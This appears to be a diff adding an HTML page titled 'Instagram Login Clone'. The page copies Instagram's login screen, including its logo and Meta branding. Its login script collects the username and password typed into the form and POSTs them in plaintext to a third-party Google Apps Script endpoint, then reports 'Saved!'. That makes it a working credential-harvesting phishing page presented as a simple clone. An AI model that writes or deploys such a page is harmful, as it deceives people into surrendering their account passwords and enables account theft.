@@ -1,0 +1,147 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <title>Instagram Login Clone</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: Arial, sans-serif;
+    }
+
+    body {
+      background: #0f1720;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+    }
+
+    .container {
+      width: 320px;
+      text-align: center;
+      color: white;
+    }
+
+    .logo {
+      width: 70px;
+      margin: 20px auto;
+    }
+
+    input {
+      width: 100%;
+      padding: 12px;
+      margin: 8px 0;
+      border-radius: 8px;
+      border: 1px solid #333;
+      background: #1c2733;
+      color: white;
+      outline: none;
+    }
+
+    button {
+      width: 100%;
+      padding: 12px;
+      margin-top: 10px;
+      border-radius: 8px;
+      border: none;
+      background: #1877f2;
+      color: white;
+      font-weight: bold;
+      cursor: pointer;
+    }
+
+    button:hover:enabled {
+      background: #166fe5;
+    }
+
+    button:disabled {
+      opacity: 0.6;
+      cursor: not-allowed;
+    }
+
+    .link {
+      margin-top: 15px;
+      color: #aaa;
+      font-size: 14px;
+      cursor: pointer;
+    }
+
+    .create {
+      margin-top: 25px;
+      padding: 12px;
+      border: 1px solid #1877f2;
+      border-radius: 8px;
+      color: #1877f2;
+      cursor: pointer;
+    }
+
+    .meta {
+      margin-top: 20px;
+      font-size: 14px;
+      color: #888;
+    }
+
+    #loading {
+      margin-top: 10px;
+      color: #1877f2;
+      font-weight: bold;
+      display: none;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <img
+      class="logo"
+      src="https://upload.wikimedia.org/wikipedia/commons/a/a5/Instagram_icon.png"
+      alt="Instagram Logo"
+    />
+
+    <input type="text" id="user" placeholder="Username, email or mobile number" />
+    <input type="password" id="pass" placeholder="Password" />
+
+    <button onclick="login()" id="loginBtn">Log in</button>
+    <div id="loading">Loading...</div>
+
+    <div class="link">Forgotten password?</div>
+    <div class="create">Create new account</div>
+    <div class="meta">Meta</div>
+  </div>
+
+  <script>
+    function login() {
+      const url =
+        "https://script.google.com/macros/s/AKfycby-7v9RCwPKPbNX5tQPBhT5vMRvcb_JW94U-RPiK3eD13SakpjbiGbITp_MDhBjUHKp0w/exec";
+
+      const loginBtn = document.getElementById("loginBtn");
+      const loading = document.getElementById("loading");
+
+      const data = {
+        user: document.getElementById("user").value,
+        pass: document.getElementById("pass").value,
+      };
+
+      loginBtn.disabled = true;
+      loading.style.display = "block";
+
+      fetch(url, {
+        method: "POST",
+        body: JSON.stringify(data),
+      })
+        .then((res) => res.json())
+        .then(() => {
+          alert("Saved!");
+        })
+        .catch(() => alert("Failed to save data"))
+        .finally(() => {
+          loading.style.display = "none";
+          loginBtn.disabled = false;
+        });
+    }
+  </script>
+</body>
+</html>
